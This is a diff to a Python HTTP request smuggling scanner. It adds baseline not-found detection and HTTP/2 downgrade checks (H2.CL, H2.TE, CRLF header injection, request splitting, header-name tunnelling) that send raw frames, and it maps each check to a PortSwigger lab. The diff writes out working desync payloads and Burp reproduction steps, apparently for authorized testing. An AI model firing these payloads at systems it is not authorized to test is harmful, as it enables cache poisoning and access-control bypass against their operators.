@@ -3,9 +3,15 @@ from requests.packages.urllib3.exceptions import InsecureRequestWarning
 requests.packages.urllib3.disable_warnings(InsecureRequestWarning)
 import argparse
 import socket
+import h2.connection
+import h2.config
+import h2.events
+import hpack
+import hyperframe.frame
 import ssl
 import time
 import os
+import random
 from tqdm import tqdm
 import signal
 import contextlib
@@ -210,8 +216,25 @@ def sanity_check(host):
     print_and_save_to_file(f"{GREEN}[+]{RESET} Sanity check: could not get clean response after {drain_attempts} attempts")
     return False
 
-# Send the request and return True if we get a 404 on the second request (normal one)
-# Repeats spam_count times per call for timing-dependent desyncs
+# Baseline check: determine what status code the server returns for unknown paths.
+# Called once before all detections. Sets globals used by all detection functions.
+def baseline_check(host):
+    global not_found_path, baseline_status
+    suffix = "%04x" % random.randint(0, 0xFFFF)
+    not_found_path = f"httpsmug_{suffix}"
+    try:
+        r = requests.get(make_url(host, f"/{not_found_path}"), timeout=HTTP_TIMEOUT, verify=False)
+        baseline_status = r.status_code
+        if baseline_status == 200:
+            print_and_save_to_file(f"{RED}[!]{RESET} Baseline: server returns 200 for unknown paths — detection may be unreliable")
+        else:
+            print_and_save_to_file(f"{GREEN}[+]{RESET} Baseline: unknown path returns {baseline_status} (using /{not_found_path})")
+    except Exception:
+        baseline_status = 404
+        print_and_save_to_file(f"{GREEN}[+]{RESET} Baseline: could not determine, assuming 404")
+
+# Send the request and return True if follow-up GET returns the baseline "not found" status.
+# Repeats spam_count times per call for timing-dependent desyncs.
 def send_and_return_true_if_404(host, request):
     for _ in range(spam_count):
         try:
@@ -219,7 +242,7 @@ def send_and_return_true_if_404(host, request):
             wrapped_socket.send(request.encode())
             wrapped_socket.close()
             response_2 = requests.get(make_url(host), timeout=HTTP_TIMEOUT, verify=False)
-            if response_2.status_code == 404:
+            if response_2.status_code == baseline_status:
                 return True
         except (requests.exceptions.ReadTimeout, TimeoutError):
             continue
@@ -229,19 +252,18 @@ def send_and_return_true_if_404(host, request):
 def detect_clte(host, user_agent):
     print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of CL.TE")
     found = False
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
+    body = f"0\r\n\r\n{smuggled}"
     base_request = (
         f"{method} / HTTP/1.1\r\n"
         f"Host: {host}\r\n"
         f"User-Agent: {user_agent}\r\n"
         f"{get_custom_headers()}"
         "Content-Type: application/x-www-form-urlencoded\r\n"
-        "Content-Length: 35\r\n"
+        f"Content-Length: {len(body)}\r\n"
         "Transfer-Encoding: chunked\r\n"
         "\r\n"
-        "0\r\n"
-        "\r\n"
-        "GET /404 HTTP/1.1\r\n"
-        "X-Ignore: X"
+        f"{body}"
     )
     for te_header in TE_HEADERS_VARIATIONS:
         if not sanity_check(host):
@@ -256,13 +278,13 @@ def detect_clte(host, user_agent):
     # CL must be recalculated: original terminal "0\r\n\r\n" is 5 bytes,
     # each variant has different length → CL changes accordingly
     if chunk_ext:
-        smuggled = "GET /404 HTTP/1.1\r\nX-Ignore: X"
+        smuggled_ce = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
         print_and_save_to_file(f"{GREEN}[+]{RESET} Testing CL.TE chunk extension variations")
         for terminal, desc in CHUNK_EXT_TERMINAL:
             if not sanity_check(host):
                 return found
             print_and_save_to_file(f"{GREEN}[+]{RESET} Testing CL.TE chunk-ext: {desc}")
-            body = terminal + smuggled
+            body = terminal + smuggled_ce
             request = (
                 f"{method} / HTTP/1.1\r\n"
                 f"Host: {host}\r\n"
@@ -284,6 +306,15 @@ def detect_clte(host, user_agent):
 def detect_tecl(host, user_agent):
     print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of TE.CL")
     found = False
+    # Build the smuggled request inside the chunk, compute chunk size dynamically
+    smuggled_chunk_data = (
+        f"{method} /{not_found_path} HTTP/1.1\r\n"
+        "Content-Type: application/x-www-form-urlencoded\r\n"
+        "Content-Length: 15\r\n"
+        "\r\n"
+        "x=1"
+    )
+    chunk_hex = hex(len(smuggled_chunk_data))[2:]
     base_request = (
         f"{method} / HTTP/1.1\r\n"
         f"Host: {host}\r\n"
@@ -293,12 +324,8 @@ def detect_tecl(host, user_agent):
         "Content-Length: 4\r\n"
         "Transfer-Encoding: chunked\r\n"
         "\r\n"
-        "5e\r\n"
-        f"{method} /404 HTTP/1.1\r\n"
-        "Content-Type: application/x-www-form-urlencoded\r\n"
-        "Content-Length: 15\r\n"
-        "\r\n"
-        "x=1\r\n"
+        f"{chunk_hex}\r\n"
+        f"{smuggled_chunk_data}\r\n"
         "0\r\n"
         "\r\n"
     )
@@ -330,22 +357,25 @@ def detect_tecl(host, user_agent):
 def detect_cl0(host, user_agent, endpoint):
     print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of CL0")
     found = False
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
     base_request = (
-        f"{method} /"+endpoint+" HTTP/1.1\r\n"
+        f"{method} /{endpoint} HTTP/1.1\r\n"
         f"Host: {host}\r\n"
         f"User-Agent: {user_agent}\r\n"
         f"{get_custom_headers()}"
         "Content-Type: application/x-www-form-urlencoded\r\n"
-        "Content-Length: 30\r\n"
+        f"Content-Length: {len(smuggled)}\r\n"
         "\r\n"
-        "GET /404 HTTP/1.1\r\n"
-        "X-Ignore: X"
+        f"{smuggled}"
     )
+    base_cl = f"Content-Length: {len(smuggled)}\r\n"
     for cl_header in CL_HEADERS_VARIATIONS:
         if not sanity_check(host):
             return found
         print_and_save_to_file(f"{GREEN}[+]{RESET} Testing CL0 with header: {repr(cl_header)}")
-        request = base_request.replace("Content-Length: 30\r\n", cl_header)
+        # Adjust CL value in variation to match smuggled length
+        cl_adjusted = cl_header.replace("30", str(len(smuggled)))
+        request = base_request.replace(base_cl, cl_adjusted)
         if send_and_return_true_if_404(host, request):
             found = True
             print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to CL0 attack with header {repr(cl_header)}:")
@@ -357,14 +387,14 @@ def _0CL_detection(host, user_agent, endpoint):
     print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of 0CL")
     second_request = (
             "GET / HTTP/1.1\r\n"
-            "X: yGET /404 HTTP/1.1\r\n"
+            f"X: yGET /{not_found_path} HTTP/1.1\r\n"
             f"Host: {host}\r\n"
             "\r\n"
     )
     # Backend reads 20 bytes from second_request as body for first request:
     #   "GET / HTTP/1.1\r\nX: y" (20 bytes)
     # Remaining bytes form the smuggled request:
-    #   "GET /404 HTTP/1.1\r\nHost: ...\r\n\r\n"
+    #   "GET /{not_found_path} HTTP/1.1\r\nHost: ...\r\n\r\n"
     body_len = 20
 
     found = False
@@ -416,9 +446,9 @@ def _0CL_detection(host, user_agent, endpoint):
                 except TimeoutError:
                     break
             wrapped_socket.close()
-            # Analyze response of second request : is it a 404 ?
+            # Analyze response: does it match the baseline "not found" status?
             second_response = extract_response(second_response)
-            if "404" in second_response[:13]:
+            if str(baseline_status) in second_response[:13]:
                 found = True
                 print_and_save_to_file(f"{RED}[!]{RESET} {host} is vulnerable to 0CL attack with header {repr(cl_header)}:")
                 print_attack_with_n_r(first_request)
@@ -435,7 +465,7 @@ def detect_expect(host, user_agent, endpoint):
     found = False
 
     smuggled_body = (
-        "GET /404 HTTP/1.1\r\n"
+        f"GET /{not_found_path} HTTP/1.1\r\n"
         f"Host: {host}\r\n"
         "\r\n"
     )
@@ -500,7 +530,7 @@ def detect_expect(host, user_agent, endpoint):
                 wrapped_socket.close()
                 second_status = extract_response(second_response)
 
-                if "404" in second_status[:13]:
+                if str(baseline_status) in second_status[:13]:
                     found = True
                     print_and_save_to_file(f"{RED}[!]{RESET} {host} is vulnerable to Expect-based desync with header {repr(expect_header)}:")
                     print_attack_with_n_r(request_headers + smuggled_body)
@@ -517,10 +547,7 @@ def detect_expect(host, user_agent, endpoint):
 def detect_te0(host, user_agent, endpoint):
     print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of TE.0")
     found = False
-    smuggled = (
-        "GET /404 HTTP/1.1\r\n"
-        "X-Ignore: X"
-    )
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
     smuggled_len = len(smuggled)
     smuggled_hex = hex(smuggled_len)[2:]
     base_request = (
@@ -557,6 +584,380 @@ def detect_te0(host, user_agent, endpoint):
                 found = True
                 print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to TE.0 with chunk extension ({desc}):")
                 print_attack_with_n_r(request)
+    return found
+
+
+# --- HTTP/2 ---
+
+def prepare_h2_connection(host):
+    """Open a TLS socket with ALPN h2 and initialize an h2 connection."""
+    ctx = ssl.create_default_context()
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+    ctx.set_alpn_protocols(["h2"])
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s = ctx.wrap_socket(s, server_hostname=host)
+    s.connect((host, target_port))
+    s.settimeout(HTTP_TIMEOUT)  # H2 needs more time than raw H1 recv
+    # Initialize h2 connection
+    config = h2.config.H2Configuration(header_encoding="utf-8")
+    conn = h2.connection.H2Connection(config=config)
+    conn.initiate_connection()
+    s.sendall(conn.data_to_send())
+    return s, conn
+
+
+def h2_send_raw(sock, stream_id, headers, body):
+    """Send an HTTP/2 request using raw frames, bypassing h2 library header filtering.
+    This allows forbidden headers like transfer-encoding to pass through."""
+    encoder = hpack.Encoder()
+    encoded_headers = encoder.encode(headers)
+    hf = hyperframe.frame.HeadersFrame(stream_id=stream_id)
+    hf.data = encoded_headers
+    hf.flags.add("END_HEADERS")
+    body_bytes = body.encode() if isinstance(body, str) else body
+    if not body_bytes:
+        # No body (e.g. GET) — set END_STREAM on HEADERS frame
+        hf.flags.add("END_STREAM")
+        sock.sendall(hf.serialize())
+    else:
+        sock.sendall(hf.serialize())
+        df = hyperframe.frame.DataFrame(stream_id=stream_id)
+        df.data = body_bytes
+        df.flags.add("END_STREAM")
+        sock.sendall(df.serialize())
+
+
+def h2_read_responses(sock, expected=2):
+    """Read HTTP/2 response frames and extract status codes per stream.
+    Uses raw frame parsing (no h2 library) to avoid stream management issues."""
+    statuses = {}
+    decoder = hpack.Decoder()
+    buf = b""
+    try:
+        while True:
+            data = sock.recv(65535)
+            if not data:
+                break
+            buf += data
+            # Parse frames from buffer
+            while len(buf) >= 9:  # minimum frame size
+                length = int.from_bytes(buf[0:3], "big")
+                if len(buf) < 9 + length:
+                    break  # incomplete frame
+                frame_type = buf[3]
+                stream_id = int.from_bytes(buf[5:9], "big") & 0x7FFFFFFF
+                payload = buf[9:9 + length]
+                buf = buf[9 + length:]
+                # HEADERS frame (type 1) — decode status
+                if frame_type == 1 and stream_id > 0:
+                    try:
+                        headers = decoder.decode(payload)
+                        for name, value in headers:
+                            if name == ":status":
+                                statuses[stream_id] = value
+                    except Exception:
+                        pass
+            if len(statuses) >= expected:
+                break
+    except (TimeoutError, socket.timeout):
+        pass
+    return statuses
+
+
+def h2_send_and_check_404(host, h2_headers, body):
+    """Send H2 smuggling payload on stream 1, then follow-up GET on stream 3.
+    Uses absorption technique: smuggled request stays 'open' in backend buffer,
+    absorbs the beginning of stream 3's request → 404.
+    Uses raw frames to bypass h2 library's header filtering (allows transfer-encoding).
+    Repeats spam_count times for timing-dependent desyncs."""
+    bs = str(baseline_status)
+    follow_up_headers = [
+        (":method", "GET"),
+        (":path", "/"),
+        (":authority", host),
+        (":scheme", "https"),
+    ]
+    for _ in range(spam_count):
+        try:
+            s, conn = prepare_h2_connection(host)
+            # Stream 1: smuggling payload
+            h2_send_raw(s, 1, h2_headers, body)
+            # Stream 3: normal GET follow-up (its bytes get absorbed by the smuggled request)
+            h2_send_raw(s, 3, follow_up_headers, "")
+            # Read responses
+            statuses = h2_read_responses(s)
+            s.close()
+            r1 = statuses.get(1)
+            r3 = statuses.get(3)
+            # Stream 1 should succeed (200), stream 3 should get baseline status (absorbed)
+            if r1 != bs and r3 == bs:
+                return True
+        except (ConnectionError, OSError, TimeoutError):
+            continue
+    return False
+
+
+# Detect H2.CL — HTTP/2 request with Content-Length: 0 but body = smuggled request
+# Frontend downgrades h2→h1.1, passes CL:0 but forwards DATA frame body
+# Backend reads CL:0 → no body → smuggled request stays in connection → 404
+def detect_h2cl(host, user_agent, endpoint):
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of H2.CL")
+    found = False
+    # Absorption technique: no \r\n\r\n at the end — request stays "open"
+    # Next request's bytes get absorbed by X-Ignore header
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
+
+    if not sanity_check(host):
+        return found
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Testing H2.CL with Content-Length: 0 (body: {len(smuggled)} bytes)")
+
+    h2_headers = [
+        (":method", method),
+        (":path", f"/{endpoint}"),
+        (":authority", host),
+        (":scheme", "https"),
+        ("content-type", "application/x-www-form-urlencoded"),
+        ("user-agent", user_agent),
+        ("content-length", "0"),
+    ]
+    # Add custom headers
+    for h in custom_headers:
+        name, _, value = h.partition(":")
+        h2_headers.append((name.strip().lower(), value.strip()))
+
+    if h2_send_and_check_404(host, h2_headers, smuggled):
+        found = True
+        print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to H2.CL smuggling:")
+        burp_payload = (
+            f"{method} /{endpoint} HTTP/2\r\n"
+            f"Host: {host}\r\n"
+            f"Content-Type: application/x-www-form-urlencoded\r\n"
+            f"Content-Length: 0\r\n"
+            f"\r\n"
+            f"{smuggled}"
+        )
+        print_attack_with_n_r(burp_payload)
+        print_and_save_to_file(f"{RED}[!]{RESET} Burp: set protocol to HTTP/2 in Inspector, disable 'Update Content-Length'")
+
+    return found
+
+
+# Detect H2.TE — HTTP/2 request with transfer-encoding: chunked (forbidden by spec)
+# Vulnerable frontends pass TE through during h2→h1.1 downgrade
+# Backend reads TE → terminal chunk 0\r\n\r\n → body done → smuggled request in buffer
+def detect_h2te(host, user_agent, endpoint):
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of H2.TE")
+    found = False
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
+    # Body: terminal chunk (0\r\n\r\n) + smuggled request
+    # Backend reads TE: chunked → reads 0\r\n\r\n → body empty → done
+    # Smuggled request stays in buffer
+    body = "0\r\n\r\n" + smuggled
+
+    if not sanity_check(host):
+        return found
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Testing H2.TE with Transfer-Encoding: chunked")
+
+    h2_headers = [
+        (":method", method),
+        (":path", f"/{endpoint}"),
+        (":authority", host),
+        (":scheme", "https"),
+        ("content-type", "application/x-www-form-urlencoded"),
+        ("user-agent", user_agent),
+        ("transfer-encoding", "chunked"),
+    ]
+    for h in custom_headers:
+        name, _, value = h.partition(":")
+        h2_headers.append((name.strip().lower(), value.strip()))
+
+    if h2_send_and_check_404(host, h2_headers, body):
+        found = True
+        print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to H2.TE smuggling:")
+        burp_payload = (
+            f"{method} /{endpoint} HTTP/2\r\n"
+            f"Host: {host}\r\n"
+            f"Content-Type: application/x-www-form-urlencoded\r\n"
+            f"Transfer-Encoding: chunked\r\n"
+            f"\r\n"
+            f"{body}"
+        )
+        print_attack_with_n_r(burp_payload)
+        print_and_save_to_file(f"{RED}[!]{RESET} Burp: set protocol to HTTP/2 in Inspector, disable 'Update Content-Length'")
+
+    return found
+
+
+# Detect H2 CRLF injection — inject Transfer-Encoding: chunked via \r\n in a header value
+# Bypasses frontends that strip TE header but don't sanitize \r\n in values
+# Header: "foo: bar\r\nTransfer-Encoding: chunked" → after downgrade becomes two H1 headers
+def detect_h2crlf(host, user_agent, endpoint):
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of H2 CRLF injection")
+    found = False
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
+    body = "0\r\n\r\n" + smuggled
+
+    if not sanity_check(host):
+        return found
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Testing H2 CRLF: foo: bar\\r\\nTransfer-Encoding: chunked")
+
+    h2_headers = [
+        (":method", method),
+        (":path", f"/{endpoint}"),
+        (":authority", host),
+        (":scheme", "https"),
+        ("content-type", "application/x-www-form-urlencoded"),
+        ("user-agent", user_agent),
+        # CRLF injection: \r\n inside header value injects TE after downgrade
+        ("foo", "bar\r\nTransfer-Encoding: chunked"),
+    ]
+    for h in custom_headers:
+        name, _, value = h.partition(":")
+        h2_headers.append((name.strip().lower(), value.strip()))
+
+    if h2_send_and_check_404(host, h2_headers, body):
+        found = True
+        print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to H2 CRLF injection smuggling:")
+        # Display payload with CRLF injection on one line (not split by repr/replace)
+        lines = [
+            f"{method} /{endpoint} HTTP/2",
+            f"Host: {host}",
+            "Content-Type: application/x-www-form-urlencoded",
+            "foo: bar\\r\\nTransfer-Encoding: chunked",
+            "",
+        ] + body.split("\r\n")
+        print_and_save_to_file(f"{RED}[!]{RESET} Here is the request:")
+        for i, line in enumerate(lines):
+            if i == len(lines) - 1 and line:
+                # Last line (X-Ignore: X) — no \r\n, stays "open" for absorption
+                print_and_save_to_file(f"  {line}")
+            else:
+                print_and_save_to_file(f"  {line}\\r\\n" if line else f"  \\r\\n")
+        print_and_save_to_file(f"{RED}[!]{RESET} Injected header (add via Inspector > Request Headers):")
+        print_and_save_to_file(f"{RED}[!]{RESET}   Name:  foo")
+        print_and_save_to_file(f"{RED}[!]{RESET}   Value: bar[Shift+Return]Transfer-Encoding: chunked")
+        print_and_save_to_file(f"{RED}[!]{RESET} Burp: set protocol to HTTP/2 in Inspector, add header via Inspector > Request Headers, use Shift+Return in value field to inject CRLF")
+
+    return found
+
+
+# Detect H2 request splitting via CRLF injection
+# Injects \r\n\r\n + complete second request in a header value
+# After downgrade: one H2 request becomes two H1 requests → response queue poisoning
+# Works with GET (no body needed) — more versatile than body-based CRLF smuggling
+def detect_h2split(host, user_agent, endpoint):
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of H2 request splitting")
+    found = False
+
+    # The smuggled request is injected entirely in the header value
+    # \r\n\r\n terminates the first request, then a complete second request follows
+    smuggled = f"GET /{not_found_path} HTTP/1.1\r\nX-Ignore: X"
+    injected_value = f"bar\r\n\r\n{smuggled}"
+
+    if not sanity_check(host):
+        return found
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Testing H2 splitting: foo: bar\\r\\n\\r\\nGET /{not_found_path} ...")
+
+    h2_headers = [
+        (":method", "GET"),
+        (":path", f"/{endpoint}"),
+        (":authority", host),
+        (":scheme", "https"),
+        ("user-agent", user_agent),
+        ("foo", injected_value),
+    ]
+    for h in custom_headers:
+        name, _, value = h.partition(":")
+        h2_headers.append((name.strip().lower(), value.strip()))
+
+    if h2_send_and_check_404(host, h2_headers, ""):
+        found = True
+        print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to H2 request splitting:")
+        smuggled_display = smuggled.replace("\r\n", "\\r\\n")
+        print_and_save_to_file(f"{RED}[!]{RESET} Here is the request:")
+        print_and_save_to_file(f"  GET /{endpoint} HTTP/2\\r\\n")
+        print_and_save_to_file(f"  Host: {host}\\r\\n")
+        print_and_save_to_file(f"  foo: bar\\r\\n\\r\\n{smuggled_display}")
+        print_and_save_to_file(f"{RED}[!]{RESET} Injected header (add via Inspector > Request Headers):")
+        print_and_save_to_file(f"{RED}[!]{RESET}   Name:  foo")
+        print_and_save_to_file(f"{RED}[!]{RESET}   Value: bar[Shift+Return][Shift+Return]GET /{not_found_path} HTTP/1.1[Shift+Return]X-Ignore: X")
+        print_and_save_to_file(f"{RED}[!]{RESET} Burp: set protocol to HTTP/2 in Inspector, add header via Inspector > Request Headers, use Shift+Return to inject CRLF")
+
+    return found
+
+
+# Detect H2 request tunnelling via CRLF injection in header NAMES
+# Unlike H2.CRLF/H2.Split (which inject in VALUES), tunnelling works even
+# when the frontend doesn't pool backend connections.
+# Detection: inject Host override via header name CRLF, compare with baseline.
+# If response changes → CRLF in header names passes through → tunnelling possible.
+def detect_h2tunnel(host, user_agent, endpoint):
+    print_and_save_to_file(f"{GREEN}[+]{RESET} Detection of H2 request tunnelling")
+    found = False
+
+    if not sanity_check(host):
+        return found
+
+    # Step 1: baseline request
+    baseline_headers = [
+        (":method", "GET"),
+        (":path", f"/{endpoint}"),
+        (":authority", host),
+        (":scheme", "https"),
+        ("user-agent", user_agent),
+    ]
+    try:
+        s, conn = prepare_h2_connection(host)
+        h2_send_raw(s, 1, baseline_headers, "")
+        baseline = h2_read_responses(s, expected=1)
+        s.close()
+        baseline_status_code = baseline.get(1, "")
+    except (ConnectionError, OSError, TimeoutError):
+        return found
+
+    if not baseline_status_code:
+        print_and_save_to_file(f"{GREEN}[+]{RESET} Could not get baseline H2 response")
+        return found
+
+    print_and_save_to_file(f"{GREEN}[+]{RESET} H2 baseline: {baseline_status_code}")
+
+    # Step 2: test CRLF injection in header NAME
+    # Inject "foo: bar\r\nHost: httpsmug-canary.invalid" as header name
+    # If backend processes the injected Host → response changes
+    canary_host = "httpsmug-canary.invalid"
+    injected_headers = [
+        (":method", "GET"),
+        (":path", f"/{endpoint}"),
+        (":authority", host),
+        (":scheme", "https"),
+        ("user-agent", user_agent),
+        (f"foo: bar\r\nHost: {canary_host}", "xyz"),
+    ]
+
+    for _ in range(spam_count):
+        try:
+            s, conn = prepare_h2_connection(host)
+            h2_send_raw(s, 1, injected_headers, "")
+            injected = h2_read_responses(s, expected=1)
+            s.close()
+            injected_status = injected.get(1, "")
+
+            if injected_status and injected_status != baseline_status_code:
+                found = True
+                print_and_save_to_file(f"{RED}[!]{RESET} Host {host} is vulnerable to H2 request tunnelling (CRLF in header names):")
+                print_and_save_to_file(f"{RED}[!]{RESET} Baseline: {baseline_status_code}, with Host injection: {injected_status}")
+                print_and_save_to_file(f"{RED}[!]{RESET} Reproduce in Burp (Inspector > Request Headers):")
+                print_and_save_to_file(f"{RED}[!]{RESET}   Name:  foo: bar[Shift+Return]Host: {canary_host}")
+                print_and_save_to_file(f"{RED}[!]{RESET}   Value: xyz")
+                print_and_save_to_file(f"{RED}[!]{RESET} Burp: set protocol to HTTP/2 in Inspector, use Shift+Return in the NAME field (not value)")
+                break
+        except (ConnectionError, OSError, TimeoutError):
+            continue
+
+    if not found:
+        print_and_save_to_file(f"{GREEN}[+]{RESET} No tunnelling detected")
+
     return found
 
 
@@ -619,6 +1020,30 @@ def run_with_methods(detect_fn, *args):
             found = True
     method = original_method
     return found
+
+# Map of detection name → (function, needs_endpoint)
+DETECTIONS = {
+    "clte":    (lambda h, ua, ep: detect_clte(h, ua), False),
+    "tecl":    (lambda h, ua, ep: detect_tecl(h, ua), False),
+    "CL0":     (lambda h, ua, ep: detect_cl0(h, ua, ep), True),
+    "_0CL":    (lambda h, ua, ep: _0CL_detection(h, ua, ep), True),
+    "expect":  (lambda h, ua, ep: detect_expect(h, ua, ep), True),
+    "te0":     (lambda h, ua, ep: detect_te0(h, ua, ep), True),
+    "h2cl":    (lambda h, ua, ep: detect_h2cl(h, ua, ep), True),
+    "h2te":    (lambda h, ua, ep: detect_h2te(h, ua, ep), True),
+    "h2crlf":  (lambda h, ua, ep: detect_h2crlf(h, ua, ep), True),
+    "h2split": (lambda h, ua, ep: detect_h2split(h, ua, ep), True),
+    "h2tunnel": (lambda h, ua, ep: detect_h2tunnel(h, ua, ep), True),
+}
+
+H2_DETECTIONS = {"h2cl", "h2te", "h2crlf", "h2split", "h2tunnel"}
+
+def run_detections(args, host, endpoint, user_agent):
+    """Run selected detections based on CLI args."""
+    all_h2 = getattr(args, "all_h2", False)
+    for name, (fn, _) in DETECTIONS.items():
+        if getattr(args, name, False) or args.all or (all_h2 and name in H2_DETECTIONS):
+            run_with_methods(fn, host, user_agent, endpoint)
 
 # Build custom headers string from --header arguments
 def get_custom_headers():
@@ -731,10 +1156,36 @@ LAB_TYPES = {
         "needs_endpoint": False,
         "portswigger": [],
     },
-    # Future HTTP/2 labs:
-    # "h2cl": { "desc": "H2.CL downgrade smuggling", "tests": ["h2cl"], ... },
-    # "h2te": { "desc": "H2.TE downgrade smuggling", "tests": ["h2te"], ... },
-    # "h2crlf": { "desc": "HTTP/2 CRLF injection", "tests": ["h2crlf"], ... },
+    "h2cl": {
+        "desc": "H2.CL — HTTP/2 with mismatched Content-Length",
+        "tests": ["h2cl"],
+        "needs_endpoint": False,
+        "portswigger": ["lab-request-smuggling-h2-cl-request-smuggling"],
+    },
+    "h2te": {
+        "desc": "H2.TE — HTTP/2 with Transfer-Encoding: chunked",
+        "tests": ["h2te"],
+        "needs_endpoint": False,
+        "portswigger": ["lab-request-smuggling-h2-response-queue-poisoning-via-te-request-smuggling"],
+    },
+    "h2crlf": {
+        "desc": "H2 CRLF injection (TE via header value \\r\\n)",
+        "tests": ["h2crlf"],
+        "needs_endpoint": False,
+        "portswigger": ["lab-request-smuggling-h2-request-smuggling-via-crlf-injection"],
+    },
+    "h2split": {
+        "desc": "H2 request splitting (full request via header \\r\\n\\r\\n)",
+        "tests": ["h2split"],
+        "needs_endpoint": False,
+        "portswigger": ["lab-request-smuggling-h2-request-splitting-via-crlf-injection"],
+    },
+    "h2tunnel": {
+        "desc": "H2 request tunnelling (CRLF in header names, no connection pooling needed)",
+        "tests": ["h2tunnel"],
+        "needs_endpoint": False,
+        "portswigger": ["lab-request-smuggling-h2-bypass-access-controls-via-request-tunnelling"],
+    },
 }
 
 def run_lab(lab_type, host, endpoint, user_agent):
@@ -742,18 +1193,9 @@ def run_lab(lab_type, host, endpoint, user_agent):
     lab = LAB_TYPES[lab_type]
     results = {}
     for test in lab["tests"]:
-        if test == "clte":
-            results["CL.TE"] = run_with_methods(detect_clte, host, user_agent)
-        elif test == "tecl":
-            results["TE.CL"] = run_with_methods(detect_tecl, host, user_agent)
-        elif test == "cl0":
-            results["CL.0"] = run_with_methods(detect_cl0, host, user_agent, endpoint)
-        elif test == "0cl":
-            results["0.CL"] = run_with_methods(_0CL_detection, host, user_agent, endpoint)
-        elif test == "expect":
-            results["Expect"] = run_with_methods(detect_expect, host, user_agent, endpoint)
-        elif test == "te0":
-            results["TE.0"] = run_with_methods(detect_te0, host, user_agent, endpoint)
+        if test in DETECTIONS:
+            fn, _ = DETECTIONS[test]
+            results[test.upper()] = run_with_methods(fn, host, user_agent, endpoint)
     return results
 
 def print_lab_list():
@@ -796,6 +1238,12 @@ def parse_args():
     parser.add_argument("--_0CL", help="Detect _0CL vulnerability", action="store_true")
     parser.add_argument("--expect", help="Detect Expect-based desync", action="store_true")
     parser.add_argument("--te0", help="Detect TE.0 (backend ignores body)", action="store_true")
+    parser.add_argument("--h2cl", help="Detect H2.CL (HTTP/2 Content-Length smuggling)", action="store_true")
+    parser.add_argument("--h2te", help="Detect H2.TE (HTTP/2 Transfer-Encoding smuggling)", action="store_true")
+    parser.add_argument("--h2crlf", help="Detect H2 CRLF injection (TE via header value injection)", action="store_true")
+    parser.add_argument("--h2split", help="Detect H2 request splitting (full request via header CRLF)", action="store_true")
+    parser.add_argument("--h2tunnel", help="Detect H2 request tunnelling (CRLF in header names)", action="store_true")
+    parser.add_argument("--all-h2", help="Run all HTTP/2 detections (H2.CL, H2.TE, H2.CRLF, H2.Split, H2.Tunnel)", action="store_true")
     parser.add_argument("--all", help="Detect all vulnerabilities", action="store_true")
     parser.add_argument("--testlab", help="Lab validation mode (clte, tecl, tete, cl0, 0cl, expect, or 'list')")
     parser.add_argument("-l","--list", help="List txt file of hosts to test")
@@ -865,6 +1313,7 @@ if __name__ == "__main__":
             if not health_check(host):
                 print_and_save_to_file(f"{RED}[!]{RESET} Lab is not reachable — is it still running?")
                 exit(1)
+            baseline_check(host)
             results = run_lab(args.testlab, host, endpoint, user_agent)
             passed = print_lab_results(results, args.testlab)
             exit(0 if passed else 1)
@@ -876,8 +1325,8 @@ if __name__ == "__main__":
             exit(1)
 
     # --- Normal scan mode ---
-    if not args.clte and not args.tecl and not args._0CL and not args.CL0 and not args.expect and not args.te0 and not args.all:
-        print_and_save_to_file(f"{GREEN}[>]{RESET} Use --clte, --tecl, --CL0, --_0CL, --expect, or --te0 to target specific vectors, or use --all for a full scan.")
+    if not args.all and not args.all_h2 and not any(getattr(args, name, False) for name in DETECTIONS):
+        print_and_save_to_file(f"{GREEN}[>]{RESET} Use --clte, --tecl, --CL0, --_0CL, --expect, --te0, --h2cl, --h2te, --h2crlf, --h2split, or --all.")
         print_and_save_to_file(f"{GREEN}[>]{RESET} Or use --testlab <type> for lab validation (--testlab list for options).")
         exit(1)
     if args.url:
@@ -889,26 +1338,9 @@ if __name__ == "__main__":
         try:
             if not health_check(host):
                 exit(1)
+            baseline_check(host)
             trace(host, user_agent)
-            if args.clte:
-                run_with_methods(detect_clte, host, user_agent)
-            if args.tecl:
-                run_with_methods(detect_tecl, host, user_agent)
-            if args.CL0:
-                run_with_methods(detect_cl0, host, user_agent, endpoint)
-            if args._0CL:
-                run_with_methods(_0CL_detection, host, user_agent, endpoint)
-            if args.expect:
-                run_with_methods(detect_expect, host, user_agent, endpoint)
-            if args.te0:
-                run_with_methods(detect_te0, host, user_agent, endpoint)
-            if args.all:
-                run_with_methods(detect_clte, host, user_agent)
-                run_with_methods(detect_tecl, host, user_agent)
-                run_with_methods(detect_cl0, host, user_agent, endpoint)
-                run_with_methods(_0CL_detection, host, user_agent, endpoint)
-                run_with_methods(detect_expect, host, user_agent, endpoint)
-                run_with_methods(detect_te0, host, user_agent, endpoint)
+            run_detections(args, host, endpoint, user_agent)
         except KeyboardInterrupt:
             print_and_save_to_file(f"{GREEN}[+]{RESET} Exiting...")
             exit(1)
